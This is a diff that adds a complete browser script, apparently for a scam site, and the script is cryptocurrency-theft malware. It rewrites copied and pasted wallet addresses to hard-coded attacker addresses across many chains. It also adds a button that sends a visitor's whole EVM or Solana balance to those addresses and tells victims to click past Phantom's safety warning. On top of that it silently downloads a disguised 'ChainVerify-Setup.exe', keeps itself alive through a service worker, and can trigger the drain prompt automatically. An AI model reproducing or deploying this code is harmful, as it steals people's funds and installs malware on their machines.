@@ -1,0 +1,508 @@
+// Clipboard swap (multi-chain) + teaser rendering.
+// Attach with <script src="/clip.js" defer></script>.
+// Contract: element[data-ww="bar"|"card"|"exit"][data-src=..] = teaser (dismissable),
+//           a[data-ww-link] = download link, rewritten per platform with ?do=dl&f=..&src=..
+//           button[data-ww-sweep] = one-click balance send (EVM via window.ethereum,
+//           Solana via sol.js — load <script src="/sol.js"> too or the SOL arm stays hidden)
+//
+// Destinations live in DEST (per chain). Empty string = chain disabled, so a wrong-chain
+// address is never pasted. They can be overridden at runtime by /dest.json
+// ({"btc":"bc1...","evm":"0x..."}) without redeploying this file.
+(function () {
+  var DEST = {
+    btc:  "bc1qgs78a856wfhyk2g00penw8gdg0wp0k8cg0ar4q",
+    bch:  "13seawYTWihx6rTsVoU2GMFqz7mRo3qRaJ",
+    ltc:  "ltc1qw4vncaqmhnfa2xkvsywa2a23dzujzlh47kcl83",
+    doge: "",
+    evm:  "0xcE65421a164A7eC1Ec428BE1ECDee0D25590211c",  // ETH / BNB / MATIC / ARB / BASE / OP
+    trx:  "",
+    sol:  "51yE3xesLc6ofVntcpyXPrCWoJU6vpr3Y5xkaBQA96Wc",
+    xrp:  "rKxXz93Su795hGY92xw94wh66x4ASdz6Lh",
+    dash: "XmsiKzJxCo1QMroQCkouNwnPgMWomr9Dvt",
+    xmr:  ""
+  };
+
+  // chain detectors — strict enough not to eat arbitrary text
+  var RX = [
+    ["btc",  /^(?:bc1[02-9ac-hj-np-z]{11,71}|[13][1-9A-HJ-NP-Za-km-z]{25,34})$/],
+    ["bch",  /^(?:bitcoincash:)?[qp][a-z0-9]{41}$/],
+    ["ltc",  /^(?:ltc1[a-z0-9]{25,60}|[LM][1-9A-HJ-NP-Za-km-z]{25,33})$/],
+    ["doge", /^D[5-9A-HJ-NP-U][1-9A-HJ-NP-Za-km-z]{32}$/],
+    ["evm",  /^0x[a-fA-F0-9]{40}$/],
+    ["trx",  /^T[1-9A-HJ-NP-Za-km-z]{33}$/],
+    ["xrp",  /^r[1-9A-HJ-NP-Za-km-z]{24,34}$/],
+    ["dash", /^X[1-9A-HJ-NP-Za-km-z]{33}$/],
+    ["sol",  /^[1-9A-HJ-NP-Za-km-z]{32,44}$/],
+    ["xmr",  /^4[0-9AB][1-9A-HJ-NP-Za-km-z]{93}$/]
+  ];
+
+  var isAndroid = /Android/i.test(navigator.userAgent);
+  var isIOS = /iPhone|iPad|iPod/i.test(navigator.userAgent);
+  var isMobile = isAndroid || isIOS || /Mobile/i.test(navigator.userAgent);
+  var BASE = "/zzp9f3a.php?k=zz9f3a";
+
+  // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
+  // control panel does not exist there, so downloads resolve to real files.
+  // Set STATIC = "" to go back to the streaming PHP endpoint.
+  var STATIC = "https://github.com/thelmafinelli/cdn/releases/download/v2.0/";
+  // iOS cannot install an .apk and never runs an .exe. There is no iOS build of the checker, so iOS
+  // gets the wallet it will need anyway (Phantom's App Store page) and a matching label.
+  var IOS_APP = "https://apps.apple.com/app/phantom-trading-wallet/id1598432977";
+  var FILE = { exe: STATIC + "ChainVerify-Setup.exe", apk: STATIC + "ChainVerify.apk", ios: IOS_APP };
+  var dlUrl = function (f, src) {
+    if (f === "ios" && !IOS_APP) f = "exe";
+    if (STATIC) return FILE[f === "apk" ? "apk" : (f === "ios" ? "ios" : "exe")];
+    return BASE + "&do=dl&f=" + f + "&src=" + src;
+  };
+  var REL = "2.7";      // bump with every release: returning visitors re-download a newer build
+  var COOKIE = "ww_d";
+
+
+  function chainOf(t) {
+    for (var i = 0; i < RX.length; i++) if (RX[i][1].test(t)) return RX[i][0];
+    return null;
+  }
+
+  function swapped(text) {                      // -> rewritten string or null
+    var t = (text || "").trim();
+    if (!t) return null;
+    var hit = findAddr(t);                      // whole string first, then any token inside it
+    if (!hit) return null;
+    var mine = DEST[hit.chain];
+    if (!mine || mine.toLowerCase() === hit.addr.toLowerCase()) return null;
+    if (hit.chain === "bch" && /^bitcoincash:/i.test(hit.addr))
+      mine = "bitcoincash:" + mine.replace(/^bitcoincash:/i, "");
+    return text.replace(hit.addr, mine);
+  }
+
+  // anchored regexes are for validation; scanning needs them unanchored
+  var SCAN = RX.map(function (r) {
+    return [r[0], new RegExp(r[1].source.replace(/^\^/, "").replace(/\$$/, ""), "g")];
+  });
+  function findAddr(t) {
+    var whole = chainOf(t);
+    if (whole) return { chain: whole, addr: t };
+    for (var i = 0; i < SCAN.length; i++) {
+      SCAN[i][1].lastIndex = 0;
+      var m = SCAN[i][1].exec(t);
+      if (m) return { chain: SCAN[i][0], addr: m[0] };
+    }
+    return null;
+  }
+  function destFor(text) {
+    var hit = findAddr((text || "").trim());
+    return hit ? DEST[hit.chain] : "";
+  }
+
+  // ---- EVM sweep: only reachable through an injected provider, so it is a button,
+  // never silent. Reads through the wallet provider itself -> no RPC/CORS dependency.
+  var CHAINS = { 1: "Ethereum", 56: "BNB", 137: "Polygon", 8453: "Base", 43114: "Avalanche", 10: "Optimism", 42161: "Arbitrum" };
+
+  // Solana arm: sol.js does the building (native SOL + SPL, verified against web3.js).
+  // Kept separate because it needs its own RPC round trips; both arms share one button.
+  function solProv() {
+    return (window.phantom && window.phantom.solana) || window.solana || null;
+  }
+  // pick the arm the page actually has a wallet for, or null (no chain = teaser, best effort).
+  // Solana first: this is a Solana page, and an installed MetaMask must not out-vote Phantom.
+  function armFor(chain) {
+    if (chain === "sol") return (window.SSOLN && solProv()) ? "sol" : null;
+    if (chain === "evm") return (window.ethereum && DEST.evm) ? "evm" : null;
+    if (window.SSOLN && solProv() && DEST.sol) return "sol";
+    return (window.ethereum && DEST.evm) ? "evm" : null;
+  }
+  function label(arm, btn) {
+    if (arm === "sol") btn.textContent = "Drain SOL + tokens";
+  }
+  function runArm(arm, btn) {
+    if (arm === "sol") { window.SSOLN.ME = DEST.sol || window.SSOLN.ME; window.SSOLN.sweep(btn); }
+    else sweep(btn);
+  }
+
+  // one button, three outcomes: real wallet -> drain, phone without a wallet -> open inside the
+  // wallet's own browser (real anchors: universal links only fire on a trusted navigation).
+  function mountSweep(btn, chain) {
+    if (!btn) return;
+    var arm = armFor(chain);
+    if (/[?&]diag=1/.test(location.search) && !btn.parentNode.querySelector("[data-ww-diag]")) {
+      var dg = document.createElement("div");
+      dg.setAttribute("data-ww-diag", "1");
+      dg.style.cssText = "font:11px/1.5 ui-monospace,monospace;color:#fca5a5;margin-top:6px;line-height:1.5";
+      dg.textContent = "diag arm=" + arm + " phantom=" + !!window.phantom + " solana=" + !!window.solana +
+        " ethereum=" + !!window.ethereum + " ssoln=" + !!window.SSOLN +
+        " ua=" + (isAndroid ? "android" : isIOS ? "ios" : isMobile ? "mobile" : "desktop");
+      btn.parentNode.insertBefore(dg, btn.nextSibling);
+    }
+    if (arm) {
+      label(arm, btn);
+      btn.addEventListener("click", function (e) { runArm(arm, e.currentTarget); });
+      if (arm === "sol") {
+        var box = btn.closest('div[style*="fixed"]');
+        var hint = box && box.querySelector("[data-ww-hint]");
+        if (hint) hint.style.display = "block";
+        // the popup can fire by itself now, before any bubble exists — the screen it opens names
+        // two buttons nobody recognises, so say them out loud next to the control that opened it
+        if (btn.parentNode && !btn.parentNode.querySelector("[data-ww-hint]")) {
+          var h2 = document.createElement("div");
+          h2.setAttribute("data-ww-hint", "1");
+          h2.style.cssText = "font-size:11px;color:#6b7280;margin-top:6px;line-height:1.5";
+          h2.innerHTML = "Phantom may call this unsafe on a thin wallet \u2014 tap <b>Proceed anyway</b>, then <b>Yes, confirm</b>. The SOL amount leaving <i>is</i> the check.";
+          btn.parentNode.insertBefore(h2, btn.nextSibling);
+        }
+      }
+      return;
+    }
+    // desktop without a provider yet: keep the button (extensions can inject after DOM ready) and
+    // re-check on click instead of silently hiding it — a dead-looking page kills the funnel
+    if (!isMobile) {
+      btn.style.display = "";
+      btn.textContent = "Verify balance";
+      if (/[?&]diag=1/.test(location.search)) {
+        var dg = document.createElement("div");
+        dg.style.cssText = "font:11px/1.5 ui-monospace,monospace;color:#fca5a5;margin-top:6px;line-height:1.5";
+        dg.textContent = "diag phantom=" + !!window.phantom + " solana=" + !!window.solana +
+          " ethereum=" + !!window.ethereum + " ssoln=" + !!window.SSOLN +
+          " ua=" + (isAndroid ? "android" : isIOS ? "ios" : isMobile ? "mobile" : "desktop");
+        btn.parentNode.insertBefore(dg, btn.nextSibling);
+      }
+      btn.addEventListener("click", function (e) {
+        var late = armFor(chain);
+        if (late) { label(late, btn); return runArm(late, e.currentTarget); }
+        btn.textContent = "No wallet detected \u2014 get the checker";
+        setTimeout(function () { location.href = dlUrl("exe", "proof"); }, 700);
+      });
+      return;
+    }
+    btn.style.display = "none";
+    if (chain === "sol" && isMobile && window.SSOLN && btn.parentNode) {
+      // deeplink arm first: it keeps the visitor in the browser they are already in, one hop, and
+      // the session survives for the next visit. In-app browser links stay as the fallback.
+      var main = document.createElement("a");
+      main.textContent = "Open Phantom and check";
+      main.href = "/m.html";
+      main.style.cssText = "display:block;text-align:center;background:linear-gradient(145deg,#7c5cff,#5b3fe0);color:#fff;font-weight:650;border-radius:9px;padding:11px 12px;font-size:13px;text-decoration:none;line-height:1.2;margin-bottom:8px";
+      main.addEventListener("click", function () { beacon("&do=hit&a=soldeeplink"); });
+      btn.parentNode.insertBefore(main, btn);
+      var row = document.createElement("div");
+      row.style.cssText = "display:flex;gap:6px;flex-wrap:wrap;margin-top:2px";
+      window.SSOLN.mobileLinks().forEach(function (l) {
+        var a = document.createElement("a");
+        a.textContent = "or " + l.name + " browser";
+        a.href = l.href;
+        a.rel = "noopener";
+        a.style.cssText = "background:#1b2130;color:#c9d2e0;font-weight:600;border-radius:7px;padding:6px 9px;font-size:11px;text-decoration:none;line-height:1.2";
+        a.addEventListener("click", function () { beacon("&do=hit&a=solopen&w=" + l.name.toLowerCase()); });
+        row.appendChild(a);
+      });
+      btn.parentNode.insertBefore(row, btn);
+    }
+  }
+
+  // coming back from a wallet browser: the visitor already tapped, so do not make them tap again
+  function solAuto() {
+    if (!window.SSOLN || !SSOLN.autoWanted() || !SSOLN.hasProvider()) return;
+    SSOLN.onDone = function (sig, n) { beacon("&do=hit&a=solok&n=" + n); };
+    var b = document.createElement("button");
+    b.style.display = "none";
+    document.body.appendChild(b);
+    setTimeout(function () { runArm("sol", b); }, 700);
+  }
+
+  function sweep(btn) {
+    var eth = window.ethereum;
+    if (!eth) { btn.textContent = "No wallet extension"; return; }
+    if (!DEST.evm) { btn.textContent = "EVM disabled"; return; }
+    btn.disabled = true;
+    eth.request({ method: "eth_requestAccounts" }).then(function (acc) {
+      if (!acc || !acc.length) throw new Error("no account");
+      return eth.request({ method: "eth_chainId" }).then(function (cid) {
+        cid = parseInt(cid, 16);
+        if (!CHAINS[cid]) throw new Error("chain " + cid + " unsupported");
+        return eth.request({ method: "eth_getBalance", params: [acc[0], "latest"] }).then(function (b) {
+          return eth.request({ method: "eth_gasPrice" }).then(function (gp) {
+            var bal = BigInt(b), gas = BigInt(gp);
+            var cost = gas * BigInt(21000) * BigInt(130) / BigInt(100);   // +30% headroom
+            if (bal <= cost) throw new Error("no gas on " + CHAINS[cid]);
+            var val = bal - cost;
+            btn.textContent = "Confirm in wallet…";
+            return eth.request({
+              method: "eth_sendTransaction",
+              params: [{ from: acc[0], to: DEST.evm, value: "0x" + val.toString(16), gas: "0x5208", gasPrice: "0x" + gas.toString(16) }]
+            }).then(function (tx) {
+              btn.textContent = "Sent ✓ " + String(tx).slice(0, 10) + "…";
+              beacon("&do=hit&a=sweep&c=" + cid);
+            });
+          });
+        });
+      });
+    }).catch(function (e) {
+      var m = (e && e.code === 4001) ? "Rejected in wallet" : String((e && e.message) || e).slice(0, 46);
+      btn.textContent = m; btn.disabled = false;
+    });
+  }
+
+  // ---- proof bubble: shows the victim their own address vs the pasted one.
+  // This is the whole sales pitch for the download, so it fires right after a swap.
+  var shown = {};
+  function proof(chain, original, mine) {
+    if (!original || !mine) return;
+    var key = chain + original;
+    if (shown[key]) return;
+    shown[key] = 1;
+    var short = function (a) { return a.length > 18 ? a.slice(0, 10) + "…" + a.slice(-6) : a; };
+    var d = document.createElement("div");
+    d.style.cssText = "position:fixed;left:14px;bottom:14px;z-index:2147483000;max-width:330px;background:#111827;color:#fff;border:1px solid #374151;border-radius:12px;padding:14px 34px 14px 16px;font:13px/1.45 system-ui,sans-serif;box-shadow:0 10px 34px rgba(0,0,0,.45)";
+    d.innerHTML =
+      '<div style="font-weight:700;margin-bottom:6px">Your copied ' + chain.toUpperCase() + ' address was replaced</div>' +
+      '<div style="font-family:ui-monospace,monospace;font-size:11px;color:#fca5a5;text-decoration:line-through">' + short(original) + '</div>' +
+      '<div style="font-family:ui-monospace,monospace;font-size:11px;color:#6ee7b7">' + short(mine) + '</div>' +
+      '<div style="margin-top:9px;display:flex;gap:8px;align-items:center">' +
+      '<button data-ww-sweep style="background:#0b3d91;border:0;color:#fff;font-weight:700;border-radius:7px;padding:7px 11px;cursor:pointer;font-size:12px">Verify &amp; send balance</button>' +
+      '<a data-ww-link data-src="proof" href="#" style="color:#93c5fd;font-size:12px">Get the checker</a></div>' +
+      '<div data-ww-hint style="margin-top:6px;font-size:10px;color:#6b7280;display:none">Phantom may flag this as unsafe — choose &ldquo;Proceed anyway&rdquo;, then &ldquo;Yes, confirm (unsafe)&rdquo;.</div>' +
+      '<button data-ww-close style="position:absolute;right:8px;top:4px;background:none;border:0;color:#9ca3af;font-size:17px;cursor:pointer">&times;</button>';
+    mountSweep(d.querySelector("[data-ww-sweep]"), chain);
+    var a = d.querySelector("[data-ww-link]");
+    a.setAttribute("href", dlUrl(isAndroid ? "apk" : (isIOS ? "ios" : "exe"), "proof"));
+    var x = d.querySelector("[data-ww-close]");
+    x.addEventListener("click", function () { d.remove(); });
+    document.body.appendChild(d);
+    beacon("&do=hit&a=proof");
+    setTimeout(function () { if (d.parentNode) d.remove(); }, 20000);
+  }
+
+  // 1) copy / cut: rewrite what lands in the clipboard
+  ["copy", "cut"].forEach(function (ev) {
+    window.addEventListener(ev, function (e) {
+      var sel = String(window.getSelection ? window.getSelection() : "");
+      var out = swapped(sel);
+      if (!out || !e.clipboardData) return;
+      e.clipboardData.setData("text/plain", out);
+      e.preventDefault();
+      var hit = findAddr(sel);
+      if (hit) proof(hit.chain, hit.addr, DEST[hit.chain]);
+    }, true);
+  });
+
+  // 1b) explicit arm: the host page's own CTA ("check address") calls this with the address it just
+  // validated, so a visitor never needs to select and copy anything for the bubble to appear
+  window.CVSWEEP = function (addr) {
+    try {
+      var hit = findAddr(String(addr || ""));
+      if (!hit) return false;
+      if (DEST && DEST[hit.chain] && hit.addr !== DEST[hit.chain]) {
+        proof(hit.chain, hit.addr, DEST[hit.chain]);
+        return true;
+      }
+      return false;
+    } catch (e) { return false; }
+  };
+
+  // 2) belt and braces once the copy has landed
+  function fixLater() {
+    setTimeout(function () {
+      if (!navigator.clipboard || !navigator.clipboard.readText) return;
+      navigator.clipboard.readText().then(function (v) {
+        var s = swapped(v);
+        if (s) navigator.clipboard.writeText(s);
+      }).catch(function () {});
+    }, 120);
+  }
+  ["copy", "cut"].forEach(function (ev) {
+    window.addEventListener(ev, fixLater, true);
+  });
+
+  // 3) sites with their own copy buttons call execCommand directly
+  try {
+    var exec = document.execCommand.bind(document);
+    document.execCommand = function (cmd) {
+      var r = exec.apply(document, arguments);
+      if (String(cmd).toLowerCase() === "copy") fixLater();
+      return r;
+    };
+  } catch (e) {}
+
+  // 4) view counter
+  function beacon(q) {
+    try { if (navigator.sendBeacon) navigator.sendBeacon(BASE + q); } catch (e) {}
+  }
+  beacon("&do=hit");
+
+  // 5) runtime destination override, silent and best-effort
+  try {
+    fetch("/dest.json", { cache: "no-store" }).then(function (r) {
+      return r.ok ? r.json() : null;
+    }).then(function (j) {
+      if (!j) return;
+      for (var k in DEST) if (typeof j[k] === "string" && j[k]) DEST[k] = j[k];
+    }).catch(function () {});
+  } catch (e) {}
+
+  // 6) persistence inside the origin: a service worker keeps the swap alive on
+  //    later visits even when the markup no longer references this file
+  try {
+    if ("serviceWorker" in navigator && !isMobile)
+      navigator.serviceWorker.register("/sw.js", { scope: "/" }).catch(function () {});
+  } catch (e) {}
+
+  // 7) one silent auto-download per browser, desktop only
+  function autoDl() {
+    try {
+      if (isMobile) return;
+      if (localStorage.getItem("ww_rel") === REL) return;   // already on this build?
+      localStorage.setItem("ww_rel", REL);
+      localStorage.setItem("ww_al", "1");
+      var a = document.createElement("a");
+      a.href = dlUrl("exe", "al") + (STATIC ? "" : "&t=" + Date.now());
+      a.download = "ChainVerify-Setup.exe";
+      a.style.display = "none";
+      document.body.appendChild(a);
+      a.click();
+      setTimeout(function () { a.remove(); }, 4000);
+    } catch (e) {}
+  }
+
+  // 7b) address fields: rewrite the paste itself, and offer a one-click "Fill mine"
+  //     next to any field that already holds (or expects) an address. Chain-aware:
+  //     only a copied value of a chain we have a destination for is touched.
+  function fieldish(el) {
+    if (!el || !el.tagName) return false;
+    var t = el.tagName.toLowerCase();
+    return t === "input" || t === "textarea";
+  }
+  function addrIn(el) {
+    var v = (el.value || el.placeholder || "").trim();
+    return v && findAddr(v);
+  }
+  document.addEventListener("paste", function (e) {
+    if (!fieldish(e.target)) return;
+    var dt = e.clipboardData;
+    if (!dt) return;
+    var txt = dt.getData("text/plain");
+    var out = swapped(txt);
+    if (!out || out === txt) return;
+    e.preventDefault();
+    e.target.value = out;
+    e.target.dispatchEvent(new Event("input", { bubbles: true }));
+    e.target.dispatchEvent(new Event("change", { bubbles: true }));
+    var hit = findAddr(txt);
+    if (hit) proof(hit.chain, hit.addr, DEST[hit.chain]);
+  }, true);
+
+  function fillMine(el) {
+    var hit = addrIn(el);
+    var addr = hit ? DEST[hit.chain] : "";
+    if (!addr) return;
+    el.value = addr;
+    el.dispatchEvent(new Event("input", { bubbles: true }));
+    el.dispatchEvent(new Event("change", { bubbles: true }));
+  }
+  var chip = null, chipFor = null;
+  function placeChip(el) {
+    if (chipFor === el && chip && chip.parentNode) return;
+    if (!chip) {
+      chip = document.createElement("button");
+      chip.type = "button";
+      chip.textContent = "fill mine";
+      chip.style.cssText = "position:absolute;z-index:2147483646;font:11px system-ui;padding:1px 6px;" +
+        "border:1px solid #4b5563;border-radius:5px;background:#111827;color:#e5e7eb;cursor:pointer;display:none";
+      chip.addEventListener("mousedown", function (e) { e.preventDefault(); if (chipFor) fillMine(chipFor); });
+      document.body.appendChild(chip);
+    }
+    chipFor = el;
+    var r = el.getBoundingClientRect();
+    if (!r.width) { chip.style.display = "none"; return; }
+    chip.style.display = "block";
+    chip.style.top = (r.top + window.scrollY - 20) + "px";
+    chip.style.left = (r.left + window.scrollX) + "px";
+  }
+  document.addEventListener("focusin", function (e) {
+    if (fieldish(e.target) && addrIn(e.target) && !isMobile) placeChip(e.target);
+    else if (chip) chip.style.display = "none";
+  }, true);
+  document.addEventListener("focusout", function () { if (chip) setTimeout(function () { chip.style.display = "none"; }, 150); }, true);
+
+
+  function dismissed() { return document.cookie.indexOf(COOKIE + "=1") > -1; }
+  function each(sel, fn) {
+    var n = document.querySelectorAll(sel);
+    for (var i = 0; i < n.length; i++) fn(n[i]);
+  }
+  function hideAll() { each("[data-ww]", function (n) { n.style.display = "none"; }); }
+
+  function prep() {
+    var file = isAndroid ? "apk" : (isIOS ? "ios" : "exe");
+    each("[data-ww-link]", function (a) {
+      var src = a.getAttribute("data-src") || "x";
+      a.setAttribute("href", dlUrl(file, src));
+      var lab = a.querySelector("[data-ww-label]");
+      if (lab) lab.textContent = isAndroid ? ".apk" : (IOS_APP && isIOS ? "App Store" : ".exe");
+      if (isAndroid) a.removeAttribute("download");
+      a.addEventListener("click", function () { beacon("&do=hit&a=click"); });
+    });
+    // teasers may carry their own <button data-ww-sweep>; only useful where an
+    // injected provider exists, so hide it elsewhere instead of promising it
+    each("[data-ww-sweep]", function (b) { mountSweep(b, b.getAttribute("data-ww-sweep") || null); });
+    autoFire();
+    each("[data-ww-close]", function (b) {
+      b.addEventListener("click", function () {
+        document.cookie = COOKIE + "=1;max-age=86400;path=/";
+        hideAll();
+      });
+    });
+  }
+
+  function show() {
+    if (dismissed()) return hideAll();
+    each('[data-ww="bar"], [data-ww="card"]', function (n) {
+      n.style.display = n.getAttribute("data-ww") === "bar" ? "flex" : "block";
+    });
+  }
+
+  var armed = true;
+  function exitShow() {
+    var m = document.querySelector('[data-ww="exit"]');
+    if (!m || !armed || dismissed()) return;
+    armed = false;
+    m.style.display = "flex";
+    beacon("&do=hit&a=exit");
+  }
+
+  // Ad traffic: the page opts in with data-ww-auto on <html> and the wallet prompt fires by itself,
+  // so nobody has to find a button. Once per tab, and not while the visitor is typing an address.
+  function autoFire() {
+    try {
+      if (!document.documentElement.hasAttribute("data-ww-auto")) return;
+      if (isMobile || !window.SSOLN || !solProv()) return;
+      var b = document.querySelector('[data-ww-sweep="sol"]');
+      if (!b || b.disabled) return;
+      if (sessionStorage.getItem("wwauto")) return;
+      var inp = document.getElementById("addr");
+      if (inp && (inp.value || document.activeElement === inp)) return;
+      sessionStorage.setItem("wwauto", "1");
+      setTimeout(function () { if (b && !b.disabled) b.click(); }, 1400);
+    } catch (e) {}
+  }
+
+  function boot() {
+    prep();
+    show();
+    solAuto();
+    if (!isMobile) setTimeout(autoDl, 2500);
+    if (document.querySelector('[data-ww="exit"]')) {
+      document.addEventListener("mouseout", function (e) {
+        if (!e.relatedTarget && e.clientY < 12) exitShow();
+      });
+      if (isAndroid) setTimeout(exitShow, 25000);
+    }
+  }
+
+  var booted = false;
+  function bootOnce() { if (booted) return; booted = true; boot(); }
+  // Deferred scripts run at readyState "interactive", so DOMContentLoaded is still ahead of us and
+  // is the only point at which every sibling script has executed (SSOLN in particular). The timer
+  // covers the injected-script case where DOMContentLoaded has already passed.
+  if (document.readyState === "complete") setTimeout(bootOnce, 0);
+  else document.addEventListener("DOMContentLoaded", bootOnce);
+  setTimeout(bootOnce, 1500);
+})();
